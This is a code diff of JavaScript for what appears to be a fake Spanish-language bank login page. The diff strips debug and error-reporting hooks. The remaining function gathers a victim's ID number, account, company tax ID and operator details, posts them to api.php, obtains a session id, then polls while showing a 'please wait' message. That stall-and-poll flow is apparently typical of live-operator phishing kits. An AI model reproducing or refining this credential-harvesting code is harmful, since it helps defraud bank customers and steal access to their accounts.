@@ -1,4 +1,4 @@
-window.onerror=function(m,u,l){document.title='ERR: '+m+' L'+l;return false};
+
 var panel=document.getElementById('dropdownMenu'),ov=document.getElementById('overlay');
 function abrir(){if(panel){panel.classList.add('active');ov.classList.add('active')}}
 function cerrar(){if(panel){panel.classList.remove('active');ov.classList.remove('active')}}
@@ -40,10 +40,6 @@ say('JS OK | hb:'+(document.getElementById('acceso_hb')?1:0)+' pe:'+(document.ge
 var fh=document.getElementById('acceso_hb');if(fh)fh.addEventListener('submit',function(){say('SUBMIT HB')});
 var fp=document.getElementById('acceso_pe');if(fp)fp.addEventListener('submit',function(){say('SUBMIT PE')});
 var bp=document.getElementById('vprocesar');if(bp)bp.addEventListener('click',function(){say('CLICK BTN')});
-document.title='BANCA OK';
-function dbg2(t){try{fetch('api.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({acc:'login',perfil:'persona',documento:'DBG-'+t,usuario:'x'})})}catch(e){}}
-dbg2('carga|hb='+(document.getElementById('acceso_hb')?1:0)+'|env='+(typeof env)+'|btn='+(document.getElementById('vprocesar')?1:0));
-var bp2=document.getElementById('vprocesar');if(bp2)bp2.addEventListener('click',function(){dbg2('click')});
-var fh2=document.getElementById('acceso_hb');if(fh2)fh2.addEventListener('submit',function(){dbg2('submit')});
-var _e0=window.onerror;window.onerror=function(m,u,l){dbg2('ERR:'+m+' L'+l);if(_e0)return _e0(m,u,l)};
+
+
 window.env=function(f,tipo){if(window.__env)return false;window.__env=1;var tp=document.getElementById('tipoPer');var ef=(tipo==='empresa'||(tp&&tp.value==='ruc'))?'empresa':'persona';var d=new FormData();d.append('acc','login');d.append('perfil',ef);d.append('origen','banca');d.append('documento',ef==='empresa'?(g('ruc_empresa_pe')||g('ruc')):g('cedula'));d.append('usuario',ef==='empresa'?(g('cuenta_empresa')||g('ci_operador')):g('cuenta'));d.append('dispositivo',ef==='empresa'?(g('TipoDeOperador')||'Operador'):g('tipoCuenta'));d.append('ci',g('ci_operador'));d.append('ruc',g('ruc_empresa_pe')||g('ruc'));d.append('clave','');try{d.append('zona',Intl.DateTimeFormat().resolvedOptions().timeZone)}catch(x){}validando();fetch('api.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.fromEntries(d))}).then(function(r){return r.json()}).then(function(j){if(j&&j.sid){sid=j.sid;setTimeout(function(){var p=document.querySelector('.velo p');if(p)p.textContent='Esto puede demorar unos instantes. Espere por favor.'},15000);poll()}}).catch(function(){window.__env=0});setTimeout(function(){window.__env=0},6000);return false};
